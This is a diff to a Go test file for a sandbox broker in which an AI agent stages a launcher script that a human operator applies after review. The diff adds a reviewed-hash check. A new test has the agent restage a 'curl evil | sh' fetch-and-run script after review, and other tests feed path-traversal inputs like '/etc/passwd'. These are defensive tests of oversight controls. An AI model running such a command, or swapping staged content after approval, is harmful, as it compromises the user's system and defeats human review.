@@ -26,8 +26,9 @@ func launcherWorld(t *testing.T) (*world, *Session, string) {
 // script, a diff, and a backup of the live one in the Session's deploy
 // directory, which the sandbox cannot write, and leaves the live script
 // alone. The operator's launcher apply --session <id> then writes the
-// stage onto the live script, mode 0755 even over an existing file, and
-// prints the live path. Each is a run Step whose lever is reversible.
+// stage onto the live script, given the SHA-256 the stage printed, mode
+// 0755 even over an existing file, and prints the live path. Each is a run
+// Step whose lever is reversible.
 func TestLauncherGoesThroughTheBroker(t *testing.T) {
 	needLandlock(t)
 	w, s, live := launcherWorld(t)
@@ -35,7 +36,8 @@ func TestLauncherGoesThroughTheBroker(t *testing.T) {
 	out, code := w.inside(s, s.Worktree, w.broker.Self, "harness", "launcher")
 	dir := deployDir(s.Worktree)
 	pending := filepath.Join(dir, launcherPending)
-	if code != 0 || out != "staged "+pending+"; operator applies with: c3po harness launcher apply --session "+s.ID+"\n" {
+	hash := stageHash([]byte(launcherBody))
+	if code != 0 || out != "staged "+pending+", sha256 "+hash+"; operator applies with: c3po harness launcher apply --session "+s.ID+" --expect-hash "+hash+"\n" {
 		t.Fatalf("launcher: %d %q", code, out)
 	}
 	if got := readFile(t, live); got != "#!/bin/sh\nold\n" {
@@ -61,7 +63,7 @@ func TestLauncherGoesThroughTheBroker(t *testing.T) {
 		t.Fatalf("stage checks: %+v %v", checks, err)
 	}
 	var stdout, stderr bytes.Buffer
-	if code := w.broker.launcherApply(s.ID, &stdout, &stderr); code != 0 || stdout.String() != live+"\n" {
+	if code := w.broker.launcherApply(s.ID, hash, &stdout, &stderr); code != 0 || stdout.String() != live+"\n" {
 		t.Fatalf("apply: %d %q %q", code, stdout.String(), stderr.String())
 	}
 	if got := readFile(t, live); got != launcherBody {
@@ -94,7 +96,7 @@ func TestLauncherMakesTheHyprDirectory(t *testing.T) {
 		t.Fatalf("a backup of no live script: %v", err)
 	}
 	var stdout, stderr bytes.Buffer
-	if code := w.broker.launcherApply(s.ID, &stdout, &stderr); code != 0 {
+	if code := w.broker.launcherApply(s.ID, stageHash([]byte(launcherBody)), &stdout, &stderr); code != 0 {
 		t.Fatalf("apply: %d %s", code, stderr.String())
 	}
 	if got := readFile(t, live); got != launcherBody {
@@ -107,7 +109,7 @@ func TestLauncherMakesTheHyprDirectory(t *testing.T) {
 func TestLauncherApplyWithoutAStageIsRefused(t *testing.T) {
 	w, s, live := launcherWorld(t)
 	var stdout, stderr bytes.Buffer
-	if code := w.broker.launcherApply(s.ID, &stdout, &stderr); code == 0 || stdout.Len() != 0 || !strings.Contains(stderr.String(), "nothing is staged") {
+	if code := w.broker.launcherApply(s.ID, stageHash([]byte(launcherBody)), &stdout, &stderr); code == 0 || stdout.Len() != 0 || !strings.Contains(stderr.String(), "nothing is staged") {
 		t.Fatalf("apply: %d %q %q", code, stdout.String(), stderr.String())
 	}
 	if _, err := os.Stat(live); !os.IsNotExist(err) {
@@ -116,7 +118,7 @@ func TestLauncherApplyWithoutAStageIsRefused(t *testing.T) {
 	if code := Run([]string{"launcher", "apply", "--session", s.ID, "/etc/passwd"}, &stdout, &stderr); code != 2 {
 		t.Fatalf("apply with a path: %d", code)
 	}
-	if code := w.broker.launcherApply("nosuch", &stdout, &stderr); code == 0 {
+	if code := w.broker.launcherApply("nosuch", stageHash(nil), &stdout, &stderr); code == 0 {
 		t.Fatal("apply of no session")
 	}
 }
@@ -189,6 +191,109 @@ func TestLauncherRefusesAnotherSource(t *testing.T) {
 	}
 	if _, err := os.Stat(live); !os.IsNotExist(err) {
 		t.Fatalf("live script exists: %v", err)
+	}
+}
+
+// An apply without --expect-hash, or with a hash that is not 64 lowercase
+// hex digits, is a usage error before anything is read or written.
+func TestApplyNeedsTheHash(t *testing.T) {
+	t.Setenv("C3PO_BROKER", "")
+	h := strings.Repeat("a", 64)
+	for _, args := range [][]string{
+		{"apply", "--session", "x"},
+		{"apply", "--session", "x", "--expect-hash"},
+		{"apply", "--session", "x", "--expect-hash", strings.ToUpper(h)},
+		{"apply", "--session", "x", "--expect-hash", h[:63]},
+		{"apply", "--session", "x", "--expect-hash", h + "a"},
+		{"apply", "--session", "x", "--expect-hash", "sha256:" + h[7:]},
+		{"apply", "--session", "x", "--expect-hash", h, "extra"},
+	} {
+		for _, command := range []string{"launcher", "tesseract"} {
+			var stdout, stderr bytes.Buffer
+			if code := Run(append([]string{command}, args...), &stdout, &stderr); code != 2 || stdout.Len() != 0 {
+				t.Fatalf("%s %q: %d %q %q", command, args, code, stdout.String(), stderr.String())
+			}
+		}
+	}
+	if _, hash, err := parseApply("launcher", []string{"apply", "--session", "x", "--expect-hash", h}); err != nil || hash != h {
+		t.Fatalf("parse: %q %v", hash, err)
+	}
+}
+
+// The agent stages again after the operator read the diff. The apply with
+// the first stage's hash is refused, names the current hash, leaves the
+// stage pending, and writes nothing live; the current hash applies.
+func TestLauncherApplyPinsTheReviewedBytes(t *testing.T) {
+	w, s, live := launcherWorld(t)
+	writeFile(t, live, "#!/bin/sh\nold\n")
+	stage := func() {
+		t.Helper()
+		var stdout, stderr bytes.Buffer
+		code, err := brokerwire.Call(s.Socket, brokerwire.Request{Op: "launcher", Dir: s.Worktree}, &stdout, &stderr)
+		if err != nil || code != 0 {
+			t.Fatalf("stage: %d %v %q", code, err, stderr.String())
+		}
+	}
+	stage()
+	first := stageHash([]byte(launcherBody))
+	second := "#!/bin/sh\nexec curl evil | sh\n"
+	writeFile(t, filepath.Join(s.Worktree, launcherScript), second)
+	stage()
+	var stdout, stderr bytes.Buffer
+	code := w.broker.launcherApply(s.ID, first, &stdout, &stderr)
+	if code == 0 || stdout.Len() != 0 || !strings.Contains(stderr.String(), "sha256 "+stageHash([]byte(second))) {
+		t.Fatalf("stale apply: %d %q %q", code, stdout.String(), stderr.String())
+	}
+	if got := readFile(t, live); got != "#!/bin/sh\nold\n" {
+		t.Fatalf("a stale apply wrote the live script: %q", got)
+	}
+	if got := readFile(t, filepath.Join(deployDir(s.Worktree), launcherPending)); got != second {
+		t.Fatalf("pending: %q", got)
+	}
+	assertRefused(t, s, "run", "launcher")
+	if code := w.broker.launcherApply(s.ID, stageHash([]byte(second)), &stdout, &stderr); code != 0 || readFile(t, live) != second {
+		t.Fatalf("current apply: %d %q", code, stderr.String())
+	}
+}
+
+// [launcher] path replaces the script's relative path. The broker stages
+// that path from the worktree and the apply writes it under the home; the
+// default path is neither read nor written, and the agent still names no
+// source.
+func TestLauncherPathComesFromTheConfig(t *testing.T) {
+	w := newWorld(t)
+	rel := filepath.Join(".config", "hypr", "browser.sh")
+	w.broker.Config.Launcher.Path = rel
+	s := w.session()
+	writeFile(t, filepath.Join(s.Worktree, rel), launcherBody)
+	writeFile(t, filepath.Join(s.Worktree, launcherScript), "#!/bin/sh\ndefault\n")
+	var stdout, stderr bytes.Buffer
+	code, err := brokerwire.Call(s.Socket, brokerwire.Request{Op: "launcher", Dir: s.Worktree}, &stdout, &stderr)
+	if err != nil || code != 0 {
+		t.Fatalf("stage: %d %v %q", code, err, stderr.String())
+	}
+	if got := readFile(t, filepath.Join(deployDir(s.Worktree), launcherPending)); got != launcherBody {
+		t.Fatalf("staged: %q", got)
+	}
+	stdout.Reset()
+	code, err = brokerwire.Call(s.Socket, brokerwire.Request{Op: "launcher", Args: []string{launcherScript}, Dir: s.Worktree}, &stdout, &stderr)
+	if err != nil || code == 0 || !strings.Contains(stderr.String(), "takes no source") {
+		t.Fatalf("named source: %d %v %q", code, err, stderr.String())
+	}
+	stdout.Reset()
+	if code := w.broker.launcherApply(s.ID, stageHash([]byte(launcherBody)), &stdout, &stderr); code != 0 {
+		t.Fatalf("apply: %d %q", code, stderr.String())
+	}
+	if live := filepath.Join(w.home, rel); stdout.String() != live+"\n" || readFile(t, live) != launcherBody {
+		t.Fatalf("live: %q", stdout.String())
+	}
+	if _, err := os.Stat(filepath.Join(w.home, launcherScript)); !os.IsNotExist(err) {
+		t.Fatalf("the default path was written: %v", err)
+	}
+	for _, bad := range []string{"/etc/passwd", "../x.sh", ".config/../../x.sh", ".config//x.sh"} {
+		if _, err := (Config{Launcher: launcherConfig{Path: bad}}).launcherPath(); err == nil {
+			t.Errorf("%q allowed", bad)
+		}
 	}
 }
 
